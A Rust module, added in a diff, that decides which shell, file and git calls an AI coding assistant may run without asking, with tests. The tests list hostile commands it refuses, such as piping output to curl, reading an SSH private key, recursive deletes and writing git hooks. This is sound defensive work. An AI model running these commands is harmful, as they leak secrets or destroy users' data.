@@ -1,0 +1,699 @@
+//! "Autonomiczny w projekcie": which calls run without asking because they stay in the chat's
+//! folders. Everything here is an allow list: what cannot be told for sure asks the user.
+//!
+//! This is no sandbox. A script started by an allowed command (`npm test`, a package's install
+//! step) can do anything the user can; the interface says so.
+
+use crate::stream::ToolCall;
+use std::path::{Component, Path, PathBuf};
+
+/// Whether `call` (arguments as it will run, see `gate::prepared_call`) may run without asking.
+/// `dirs` are the folders of the chat, the project first. Desktop control, MCP tools, the MCP
+/// servers' management and the web are never allowed here.
+pub fn allows(call: &ToolCall, dirs: &[String]) -> bool {
+    let roots = roots(dirs);
+    if roots.is_empty() {
+        return false;
+    }
+    let Ok(args) = serde_json::from_str::<serde_json::Value>(&call.arguments) else { return false };
+    match call.name.as_str() {
+        "write_file" | "edit_file" => args["path"].as_str().is_some_and(|p| {
+            let p = Path::new(p);
+            p.is_absolute() && real(p).is_some_and(|t| inside(&t, &roots) && !in_git_dir(&t))
+        }),
+        crate::git::COMMIT_TOOL => {
+            args["path"].as_str().is_some_and(|p| real(Path::new(p)).is_some_and(|t| inside(&t, &roots)))
+        }
+        // Every call of the subtask goes through the same gate.
+        crate::delegate::TOOL => true,
+        "run_command" | crate::procs::START_TOOL => {
+            let Some(command) = args["command"].as_str() else { return false };
+            let Some(cwd) = args["cwd"].as_str().filter(|c| Path::new(c).is_absolute()) else { return false };
+            real(Path::new(cwd)).is_some_and(|c| inside(&c, &roots) && command_allowed(command, c, &roots))
+        }
+        _ => false,
+    }
+}
+
+/// The folders that count as a project: existing ones, but never a whole drive or a folder that
+/// holds the user's profile or Windows.
+fn roots(dirs: &[String]) -> Vec<PathBuf> {
+    let guarded: Vec<PathBuf> = ["USERPROFILE", "HOME", "SystemRoot"]
+        .iter()
+        .filter_map(std::env::var_os)
+        .filter_map(|v| std::fs::canonicalize(v).ok())
+        .collect();
+    dirs.iter()
+        .filter_map(|d| std::fs::canonicalize(d).ok())
+        .filter(|d| d.parent().is_some() && !guarded.iter().any(|g| g.starts_with(d)))
+        .collect()
+}
+
+fn inside(target: &Path, roots: &[PathBuf]) -> bool {
+    roots.iter().any(|r| target.starts_with(r))
+}
+
+fn in_git_dir(path: &Path) -> bool {
+    path.components().any(|c| {
+        let name = c.as_os_str().to_string_lossy().to_lowercase();
+        let name = name.trim_end_matches(['.', ' ']);
+        // `.git::$INDEX_ALLOCATION` is `.git` too: a name with a stream is never taken as safe.
+        name == ".git" || name == "git~1" || matches!(c, Component::Normal(_)) && name.contains(':')
+    })
+}
+
+/// Where `path` (absolute) really is: links resolved for the part that exists, the rest appended.
+/// `None` for `..` in the missing part or a link that leads nowhere.
+fn real(path: &Path) -> Option<PathBuf> {
+    let mut at = path.to_path_buf();
+    let mut missing = Vec::new();
+    loop {
+        if let Ok(found) = std::fs::canonicalize(&at) {
+            return Some(missing.iter().rev().fold(found, |p, name| p.join(name)));
+        }
+        // It is there, yet cannot be followed: a dangling link would be written through.
+        if std::fs::symlink_metadata(&at).is_ok() {
+            return None;
+        }
+        match at.components().next_back()? {
+            Component::Normal(name) => missing.push(name.to_os_string()),
+            _ => return None,
+        }
+        at.pop();
+    }
+}
+
+/// `path` with `.` and `..` worked out without looking at the disk.
+fn lexical(path: &Path) -> PathBuf {
+    let mut out = PathBuf::new();
+    for c in path.components() {
+        match c {
+            Component::CurDir => {}
+            Component::ParentDir => {
+                out.pop();
+            }
+            other => out.push(other.as_os_str()),
+        }
+    }
+    out
+}
+
+/// What joins a command to the one before it.
+#[derive(Clone, Copy, PartialEq)]
+enum Join {
+    /// `&&`: runs only when the one before succeeded.
+    Then,
+    Other,
+}
+
+/// The commands of a `cmd` line: what joins each to the one before and its words (quotes removed).
+/// `None` when the line uses anything whose effect cannot be read from it.
+fn parse(line: &str) -> Option<Vec<(Join, Vec<String>)>> {
+    // `%VAR%` expands even inside quotes; a line break starts another command. Other blanks and
+    // control characters may split words differently here than in `cmd`.
+    let odd = |c: char| (c.is_control() || c.is_whitespace()) && c != ' ' && c != '\t';
+    if line.contains('%') || line.contains(odd) {
+        return None;
+    }
+    let chars: Vec<char> = line.chars().collect();
+    let mut commands = Vec::new();
+    let (mut words, mut word, mut quoted, mut started, mut join) =
+        (Vec::new(), String::new(), false, false, Join::Other);
+    let mut i = 0;
+    while i < chars.len() {
+        let c = chars[i];
+        if c == '"' {
+            quoted = !quoted;
+            started = true;
+        } else if quoted {
+            word.push(c);
+        } else if let Some(length) = harmless_redirect(&chars[i..]).filter(|_| !started) {
+            i += length;
+            continue;
+        } else if matches!(c, '^' | '<' | '>' | '(' | ')' | ',' | ';' | '$' | '`') {
+            return None;
+        } else if c.is_whitespace() || c == '&' || c == '|' {
+            if started {
+                words.push(std::mem::take(&mut word));
+                started = false;
+            }
+            if c == '&' || c == '|' {
+                if words.is_empty() {
+                    return None;
+                }
+                let double = chars.get(i + 1) == Some(&c);
+                commands.push((join, std::mem::take(&mut words)));
+                join = if double && c == '&' { Join::Then } else { Join::Other };
+                i += usize::from(double);
+            }
+        } else {
+            word.push(c);
+            started = true;
+        }
+        i += 1;
+    }
+    if quoted {
+        return None;
+    }
+    if started {
+        words.push(word);
+    }
+    if words.is_empty() {
+        return None;
+    }
+    commands.push((join, words));
+    Some(commands)
+}
+
+/// `2>&1`, `>nul`, `2>nul` as a whole word: they write no file.
+fn harmless_redirect(rest: &[char]) -> Option<usize> {
+    ["2>&1", "1>nul", "2>nul", ">nul"].iter().find_map(|r| {
+        let n = r.chars().count();
+        let same = rest.len() >= n && rest.iter().zip(r.chars()).all(|(a, b)| a.to_ascii_lowercase() == b);
+        let ends = rest.get(n).is_none_or(|c| c.is_whitespace() || *c == '&' || *c == '|');
+        (same && ends).then_some(n)
+    })
+}
+
+fn command_allowed(line: &str, mut cwd: PathBuf, roots: &[PathBuf]) -> bool {
+    let Some(commands) = parse(line) else { return false };
+    // After `cd` into a folder that is not there yet, only `&&` keeps the rest inside it.
+    let mut needs_then = false;
+    for (join, words) in commands {
+        if needs_then && join != Join::Then {
+            return false;
+        }
+        let program = words[0].to_lowercase();
+        let args = &words[1..];
+        if matches!(program.as_str(), "cd" | "chdir" | "pushd") {
+            let args: Vec<&String> = args.iter().filter(|a| !a.eq_ignore_ascii_case("/d")).collect();
+            match args.as_slice() {
+                [] => {}
+                [to] if path_stays(to, &cwd, roots) && !to.contains(['*', '?']) => {
+                    cwd = lexical(&cwd.join(to.as_str()));
+                    needs_then |= !cwd.is_dir();
+                }
+                _ => return false,
+            }
+            continue;
+        }
+        if !program_allowed(&program, args, &cwd, roots) {
+            return false;
+        }
+    }
+    true
+}
+
+/// Whether the word `arg`, taken as a path from `cwd`, stays in the project. Words that are no
+/// paths (a package name, a test filter) stay by themselves.
+fn path_stays(arg: &str, cwd: &Path, roots: &[PathBuf]) -> bool {
+    if arg.contains("://") || arg.starts_with('~') || arg.starts_with("\\\\") || arg.starts_with("//") {
+        return false;
+    }
+    let bytes = arg.as_bytes();
+    let drive = bytes.len() >= 2 && bytes[0].is_ascii_alphabetic() && bytes[1] == b':';
+    // `C:file` is relative to another folder of that drive; a colon elsewhere names a stream or
+    // hides a path (`file:../x`).
+    if drive && !matches!(bytes.get(2), Some(b'\\' | b'/')) {
+        return false;
+    }
+    if arg.contains(":\\") && !drive || arg.contains(":/") && !drive {
+        return false;
+    }
+    let dots = |part: &str| part.len() >= 2 && part.starts_with('.') && part.chars().all(|c| c == '.' || c == ' ');
+    if arg.split(['\\', '/', ':', '=']).any(|part| dots(part) && part != "..") {
+        return false;
+    }
+    if arg.split(['\\', '/', ':', '=']).any(|part| part == "..") && arg[usize::from(drive) * 2..].contains(':') {
+        return false;
+    }
+    // Links are followed where they are, so `link\..\x` is worked out before `..` is.
+    let joined = cwd.join(arg);
+    let plain = lexical(&joined);
+    let known = plain.ancestors().find(|a| std::fs::symlink_metadata(a).is_ok());
+    inside_lexically(&plain, roots) && known.and_then(real).is_some_and(|k| inside(&k, roots))
+}
+
+fn inside_lexically(path: &Path, roots: &[PathBuf]) -> bool {
+    let norm = |p: &Path| p.to_string_lossy().trim_start_matches(r"\\?\").replace('\\', "/").to_lowercase();
+    let path = norm(path);
+    roots.iter().map(|r| norm(r)).any(|r| path == r || path.starts_with(&format!("{r}/")))
+}
+
+/// Every word that may name a file stays in the project: whole words and the values of flags.
+fn words_stay(args: &[String], cwd: &Path, roots: &[PathBuf]) -> bool {
+    args.iter().all(|a| {
+        if a.starts_with('-') {
+            match a.split_once('=') {
+                Some((_, value)) => path_stays(value, cwd, roots),
+                // A path glued to a short flag (`-o..\x`, `-oC:\x`) cannot be taken apart.
+                None => !a.contains("..") && !a.contains(':') && !a.contains('\\'),
+            }
+        } else {
+            path_stays(a, cwd, roots)
+        }
+    })
+}
+
+fn has(args: &[String], any: &[&str]) -> bool {
+    args.iter().any(|a| {
+        let flag = a.split('=').next().unwrap_or(a).to_lowercase();
+        any.contains(&flag.as_str())
+    })
+}
+
+fn program_allowed(program: &str, args: &[String], cwd: &Path, roots: &[PathBuf]) -> bool {
+    // Commands of `cmd` itself; they take `/x` switches.
+    if matches!(
+        program,
+        "dir"
+            | "type"
+            | "findstr"
+            | "find"
+            | "where"
+            | "echo"
+            | "more"
+            | "sort"
+            | "tree"
+            | "ver"
+            | "mkdir"
+            | "md"
+            | "copy"
+            | "move"
+            | "ren"
+            | "rename"
+            | "del"
+            | "erase"
+            | "rmdir"
+            | "rd"
+    ) {
+        return builtin_allowed(program, args, cwd, roots);
+    }
+    // A program named by a path could be anything.
+    let program = program.strip_suffix(".cmd").or_else(|| program.strip_suffix(".exe")).unwrap_or(program);
+    if matches!(args, [v] if v == "--version" || v == "-v")
+        && matches!(program, "node" | "npm" | "npx" | "pnpm" | "yarn" | "git" | "cargo" | "rustc" | "python" | "tsc")
+    {
+        return true;
+    }
+    let sub = args.first().map(|s| s.to_lowercase()).unwrap_or_default();
+    let rest = args.get(1..).unwrap_or_default();
+    match program {
+        "npm" | "pnpm" | "yarn" => package_manager_allowed(program, &sub, rest, cwd, roots),
+        "npx" => {
+            let tool = sub.split('@').next().unwrap_or_default();
+            matches!(
+                tool,
+                "tsc"
+                    | "vite"
+                    | "vitest"
+                    | "jest"
+                    | "eslint"
+                    | "prettier"
+                    | "ng"
+                    | "playwright"
+                    | "tailwindcss"
+                    | "create-vite"
+            ) && tool_allowed(rest, cwd, roots)
+        }
+        "tsc" | "vite" | "vitest" | "jest" | "eslint" | "prettier" | "ng" => tool_allowed(args, cwd, roots),
+        // A script of the project, never code given on the command line.
+        "node" | "python" | "py" => {
+            let script = match args {
+                [first, ..] if program == "node" && first == "--test" => true,
+                [m, module, ..] if program != "node" && m == "-m" => matches!(module.as_str(), "pytest" | "unittest"),
+                [first, ..] => !first.starts_with('-') && first.contains('.'),
+                [] => false,
+            };
+            script && words_stay(args, cwd, roots)
+        }
+        "pytest" => words_stay(args, cwd, roots),
+        "cargo" => {
+            matches!(sub.as_str(), "build" | "test" | "check" | "clippy" | "fmt" | "run" | "add" | "new" | "init")
+                && !has(rest, &["--config", "--registry", "--index", "--git"])
+                && words_stay(rest, cwd, roots)
+        }
+        "git" => git_allowed(&sub, rest, cwd, roots),
+        _ => false,
+    }
+}
+
+/// A build or test tool: nothing that publishes, changes settings of the computer or opens the
+/// server to the network.
+fn tool_allowed(args: &[String], cwd: &Path, roots: &[PathBuf]) -> bool {
+    !args.iter().any(|a| matches!(a.to_lowercase().as_str(), "deploy" | "publish" | "-g"))
+        && !has(args, &["--global", "--host"])
+        && words_stay(args, cwd, roots)
+}
+
+fn package_manager_allowed(program: &str, sub: &str, rest: &[String], cwd: &Path, roots: &[PathBuf]) -> bool {
+    let elsewhere = [
+        "-g",
+        "--global",
+        "--location",
+        "--prefix",
+        "--userconfig",
+        "--globalconfig",
+        "--cache",
+        "--registry",
+        "--script-shell",
+        "--shell",
+        "--dir",
+        "-c",
+        "--cwd",
+        "--host",
+    ];
+    // npm also takes a shortened flag (`--globa`) and short flags put together (`-Dg`).
+    let shortened = |a: &String| {
+        let flag = a.split('=').next().unwrap_or(a).to_lowercase();
+        match flag.strip_prefix("--") {
+            Some(name) => name.len() >= 2 && elsewhere.iter().any(|e| e.starts_with(&flag)),
+            None => flag.starts_with('-') && flag.contains(['g', 'c']),
+        }
+    };
+    if has(rest, &elsewhere) || rest.iter().any(shortened) || !words_stay(rest, cwd, roots) {
+        return false;
+    }
+    match sub {
+        "" => program == "yarn",
+        "install" | "i" | "ci" | "add" | "uninstall" | "remove" | "test" | "t" | "start" | "ls" | "list"
+        | "outdated" | "view" | "info" | "init" | "build" | "lint" => true,
+        "create" => rest.first().is_some_and(|t| t == "vite" || t.starts_with("vite@")),
+        "run" | "run-script" => rest.first().is_none_or(|script| {
+            let s = script.to_lowercase();
+            !["deploy", "publish", "release", "push"].iter().any(|w| s.contains(w))
+        }),
+        _ => false,
+    }
+}
+
+/// Git that only reads or records work: nothing that talks to a server, rewrites history or
+/// throws changes away.
+fn git_allowed(sub: &str, rest: &[String], cwd: &Path, roots: &[PathBuf]) -> bool {
+    if has(rest, &["--ext-diff", "--textconv", "--amend", "--no-verify"]) {
+        return false;
+    }
+    match sub {
+        "commit" => {
+            // The message is text, not a path.
+            let mut message = false;
+            let paths: Vec<String> = rest
+                .iter()
+                .filter(|a| {
+                    let skip = message;
+                    message = matches!(a.as_str(), "-m" | "-am");
+                    !skip && !a.starts_with("--message=")
+                })
+                .cloned()
+                .collect();
+            words_stay(&paths, cwd, roots)
+        }
+        "status" | "diff" | "log" | "show" | "add" | "init" | "rev-parse" | "ls-files" | "blame" => {
+            words_stay(rest, cwd, roots)
+        }
+        "branch" => rest.iter().all(|a| matches!(a.as_str(), "-a" | "-v" | "--list" | "--show-current")),
+        _ => false,
+    }
+}
+
+fn builtin_allowed(program: &str, args: &[String], cwd: &Path, roots: &[PathBuf]) -> bool {
+    // `/s`, `/b`, `/a:-d`: a switch holds no path.
+    let is_switch = |a: &str| {
+        let mut c = a.chars();
+        c.next() == Some('/')
+            && c.next().is_some_and(|x| x.is_ascii_alphabetic() || x == '?')
+            && match c.next() {
+                None => true,
+                Some(':') => c.all(|x| x.is_ascii_alphanumeric() || x == '-'),
+                Some(_) => false,
+            }
+    };
+    if program == "echo" {
+        return true;
+    }
+    let (switches, words): (Vec<&String>, Vec<&String>) =
+        args.iter().partition(|a| is_switch(a) || (program == "findstr" && a.to_lowercase().starts_with("/c:")));
+    if !words.iter().all(|w| path_stays(w, cwd, roots)) {
+        return false;
+    }
+    // `=` separates words for `cmd` and `+` joins files in `copy`: `type a=..\x` reads two.
+    if words.iter().any(|w| w.contains('=') || (program == "copy" && w.contains('+'))) {
+        return false;
+    }
+    let reads = matches!(program, "dir" | "type" | "findstr" | "find" | "where" | "more" | "sort" | "tree" | "ver");
+    if reads {
+        // `sort /o file` writes; its target is checked above like every word.
+        return true;
+    }
+    if words.iter().any(|w| in_git_dir(Path::new(w.as_str()))) {
+        return false;
+    }
+    let recursive = switches.iter().any(|s| s.to_lowercase().starts_with("/s"));
+    match program {
+        // One named file or one empty folder; more than that asks.
+        "del" | "erase" => {
+            !recursive
+                && matches!(words.as_slice(), [one] if !one.contains(['*', '?']) && !cwd.join(one.as_str()).is_dir())
+        }
+        "rmdir" | "rd" => !recursive && words.len() == 1,
+        _ => !words.is_empty(),
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use serde_json::json;
+    use tempfile::TempDir;
+
+    struct Project {
+        _root: TempDir,
+        dir: PathBuf,
+    }
+
+    impl Project {
+        fn new() -> Self {
+            let root = TempDir::new().unwrap();
+            let dir = root.path().join("projekt");
+            std::fs::create_dir_all(dir.join("src")).unwrap();
+            std::fs::create_dir_all(dir.join(".git")).unwrap();
+            std::fs::write(dir.join("src").join("a.ts"), "x").unwrap();
+            std::fs::write(root.path().join("sekret.txt"), "x").unwrap();
+            Self { _root: root, dir }
+        }
+        fn dirs(&self) -> Vec<String> {
+            vec![self.dir.display().to_string()]
+        }
+        fn path(&self, rel: &str) -> String {
+            self.dir.join(rel).display().to_string()
+        }
+        fn run(&self, command: &str) -> bool {
+            let args = json!({ "command": command, "cwd": self.dir });
+            allows(&ToolCall { id: "c".into(), name: "run_command".into(), arguments: args.to_string() }, &self.dirs())
+        }
+        fn tool(&self, name: &str, args: serde_json::Value) -> bool {
+            allows(&ToolCall { id: "c".into(), name: name.into(), arguments: args.to_string() }, &self.dirs())
+        }
+    }
+
+    #[test]
+    fn files_of_the_project_are_written_and_others_ask() {
+        let p = Project::new();
+        for tool in ["write_file", "edit_file"] {
+            assert!(p.tool(tool, json!({ "path": p.path("src/a.ts") })), "{tool}");
+            assert!(p.tool(tool, json!({ "path": p.path("nowy/gleboko/b.ts") })), "new folders");
+            assert!(!p.tool(tool, json!({ "path": p.path("../sekret.txt") })), "out with ..");
+            assert!(!p.tool(tool, json!({ "path": p.path("nowy/../../x.txt") })), ".. after a missing folder");
+            assert!(!p.tool(tool, json!({ "path": p.path(".git/hooks/pre-commit") })), "hooks run code");
+            assert!(!p.tool(tool, json!({ "path": p.path(".git::$INDEX_ALLOCATION/config") })), "a stream name");
+            assert!(!p.tool(tool, json!({ "path": "src/a.ts" })), "not resolved");
+        }
+    }
+
+    #[test]
+    fn without_a_folder_nothing_runs_and_a_whole_drive_is_no_project() {
+        let call = ToolCall {
+            id: "c".into(),
+            name: "run_command".into(),
+            arguments: json!({ "command": "npm test", "cwd": "C:\\" }).to_string(),
+        };
+        assert!(!allows(&call, &[]));
+        assert!(!allows(&call, &["C:\\".to_string()]));
+        if let Ok(home) = std::env::var("USERPROFILE").or_else(|_| std::env::var("HOME")) {
+            assert!(roots(&[home]).is_empty(), "the whole profile is no project");
+        }
+    }
+
+    #[test]
+    fn typical_project_commands_run() {
+        let p = Project::new();
+        for command in [
+            "npm install",
+            "npm install react@18 @types/react",
+            "npm install -D \"vite@^7\"",
+            "npm ci",
+            "npm test",
+            "npm test -- --watch=false",
+            "npm run build",
+            "npm run build 2>&1",
+            "npm create vite@latest aplikacja -- --template react-ts",
+            "npm create vite@latest app && cd app && npm install",
+            "npx tsc --noEmit",
+            "npx vitest run src/a.ts",
+            "node skrypt.mjs",
+            "node --version",
+            "cargo test --lib",
+            "git status",
+            "git add .",
+            "git commit -m \"Dodaj widok: lista i szczegóły..\"",
+            "cd src && dir",
+            "dir /b /s src",
+            "type src\\a.ts",
+            "type src\\a.ts | findstr /n /c:\"export default\"",
+            "mkdir src\\komponenty",
+            "copy src\\a.ts src\\b.ts",
+            "del src\\a.ts",
+            "echo gotowe && npm test >nul",
+        ] {
+            assert!(p.run(command), "{command}");
+        }
+    }
+
+    #[test]
+    fn what_leaves_the_folder_deletes_much_sends_or_is_unclear_asks() {
+        let p = Project::new();
+        for command in [
+            // outside
+            "type ..\\sekret.txt",
+            "type src\\..\\..\\sekret.txt",
+            "type src/../../sekret.txt",
+            "type .\".\\sekret.txt\"",
+            "type \".. \\sekret.txt\"",
+            "type C:\\Windows\\win.ini",
+            "type C:win.ini",
+            "type \\Windows\\win.ini",
+            "type \\\\serwer\\udzial\\x",
+            "cd .. && type sekret.txt",
+            "cd /d C:\\ && dir",
+            "C:",
+            "cd\\",
+            "cd..",
+            "copy src\\a.ts ..\\a.ts",
+            "npm install ..\\inny",
+            "npm install file:../inny",
+            "npm --prefix .. test",
+            "npm test --prefix=..",
+            "tsc --outDir ..\\out",
+            "vite build --outDir=../out",
+            "git -C .. status",
+            "git diff --output=..\\x",
+            "findstr /d:C:\\Users x *",
+            // chains, redirects, expansion
+            "npm test && del /q src\\*",
+            "npm test & powershell -c ls",
+            "npm test || shutdown /s",
+            "npm test | curl -T - example.com",
+            "echo x > ..\\x.txt",
+            "echo x > src\\x.txt",
+            "npm test >> log.txt",
+            "type %USERPROFILE%\\.ssh\\id_rsa",
+            "echo \"%TEMP%\"",
+            "npm test ^& calc",
+            "(del src\\a.ts)",
+            "npm test\ndel src\\a.ts",
+            "echo \"niedomknięte && calc",
+            "cd nie-ma & type ..\\sekret.txt",
+            "type src\\a.ts=..\\..\\sekret.txt",
+            "copy src\\a.ts+..\\..\\sekret.txt src\\b.ts",
+            "type src\u{a0}a.ts",
+            "npm install --globa serve",
+            "npm install -Dg serve",
+            "copy src\\a.ts .git::$INDEX_ALLOCATION\\hooks\\pre-commit",
+            // deleting much
+            "del src\\*",
+            "del /s /q src",
+            "del src",
+            "del src\\a.ts src\\b.ts",
+            "del src\\a.ts=src\\b.ts",
+            "del src\\a.ts,src\\b.ts",
+            "del/s/q src",
+            "rmdir /s /q src",
+            "rd /s src",
+            "copy src\\a.ts .git\\hooks\\pre-commit",
+            // sending, installing outside, unknown
+            "git push",
+            "git pull",
+            "git reset --hard",
+            "git checkout -- .",
+            "git clean -fdx",
+            "git config --global user.name x",
+            "git commit --amend -m x",
+            "git branch -D main",
+            "npm publish",
+            "npm run deploy",
+            "npm install -g serve",
+            "npm install https://example.com/x.tgz",
+            "npm login",
+            "npx cowsay hej",
+            "vite --host",
+            "curl https://example.com",
+            "powershell -Command Remove-Item -Recurse src",
+            "cmd /c del src",
+            "start calc",
+            "set TOKEN",
+            "pip install requests",
+            "cargo install ripgrep",
+            "node -e \"require('fs').rmSync('..')\"",
+            "node -r ./x.js y.js",
+            "python -c \"print()\"",
+            "nieznany-program",
+            ".\\skrypt.bat",
+            "",
+        ] {
+            assert!(!p.run(command), "{command}");
+        }
+    }
+
+    #[test]
+    fn the_working_folder_must_be_in_the_project() {
+        let p = Project::new();
+        let outside = p.dir.parent().unwrap();
+        for cwd in [outside.display().to_string(), p.path(".."), "src".to_string()] {
+            assert!(!p.tool("run_command", json!({ "command": "npm test", "cwd": cwd })), "{cwd}");
+        }
+        assert!(p.tool("start_process", json!({ "command": "npm run dev", "cwd": p.path("src") })));
+        assert!(!p.tool("start_process", json!({ "command": "npm run dev" })));
+    }
+
+    #[test]
+    fn a_link_that_leads_out_asks() {
+        let p = Project::new();
+        let outside = p.dir.parent().unwrap().join("obok");
+        std::fs::create_dir(&outside).unwrap();
+        let link = p.dir.join("skrot");
+        #[cfg(windows)]
+        let made = std::process::Command::new("cmd")
+            .args(["/C", "mklink", "/J"])
+            .arg(&link)
+            .arg(&outside)
+            .output()
+            .is_ok_and(|o| o.status.success());
+        #[cfg(not(windows))]
+        let made = std::os::unix::fs::symlink(&outside, &link).is_ok();
+        assert!(made, "the link was not created");
+        assert!(!p.tool("write_file", json!({ "path": p.path("skrot/x.txt") })));
+        assert!(!p.run("type skrot\\sekret.txt"));
+        assert!(!p.run("cd skrot && dir"));
+        assert!(!p.tool("run_command", json!({ "command": "npm test", "cwd": p.path("skrot") })));
+    }
+
+    #[test]
+    fn everything_else_asks() {
+        let p = Project::new();
+        for name in ["mcp__obcy__wyslij", "mcp_add_server", "click", "screenshot", "forget", "fetch_url"] {
+            assert!(!p.tool(name, json!({ "path": p.path("src/a.ts") })), "{name}");
+        }
+        assert!(p.tool("git_commit", json!({ "path": p.path(""), "message": "x" })));
+        assert!(!p.tool("git_commit", json!({ "path": p.path(".."), "message": "x" })));
+    }
+}
